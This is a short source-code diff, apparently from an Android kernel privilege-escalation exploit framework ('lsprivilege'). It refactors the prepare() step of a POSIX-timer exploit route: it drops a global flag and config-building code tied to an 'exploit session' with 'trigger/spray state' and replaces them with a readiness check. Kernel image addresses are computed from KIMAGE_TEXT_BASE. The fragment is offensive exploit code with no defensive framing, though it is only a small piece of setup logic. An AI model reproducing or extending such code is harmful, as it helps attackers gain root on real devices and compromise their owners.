@@ -14,11 +14,6 @@ namespace lsprivilege::route {
     namespace {
         constexpr uint64_t kPosixTimerFullCap = 0x1ffffffffffULL;
 
-        /* The core keeps its trigger/spray state for the process lifetime
-         * because the kernel references cannot be reclaimed. Written once by
-         * prepare(); the route-level singleton is the documented exception. */
-        bool g_core_ready = false;
-
         uint64_t image_address(uint64_t offset) noexcept {
             return static_cast<uint64_t>(kernel::KIMAGE_TEXT_BASE) + offset;
         }
@@ -97,19 +92,13 @@ namespace lsprivilege::route {
 
     int32_t PosixTimerRoute::prepare() noexcept {
 #if defined(__ANDROID__)
-        struct ptimer_config config{};
-        if (!request_ || !posix_timer_build_config(session::g_exploit_session.profile,
-                                                   session::g_exploit_session.addresses,
-                                                   &config)) {
+        if (!request_) {
             status = {.code = ROUTE_UNSUPPORTED};
             return -1;
         }
-        if (!g_core_ready) {
-            if (ptimer_setup(&config) != 0) {
-                status = {.code = ROUTE_DIRTY_FAILURE};
-                return -1;
-            }
-            g_core_ready = true;
+        if (!ptimer_ready()) {
+            status = {.code = ROUTE_DIRTY_FAILURE};
+            return -1;
         }
         return 0;
 #else
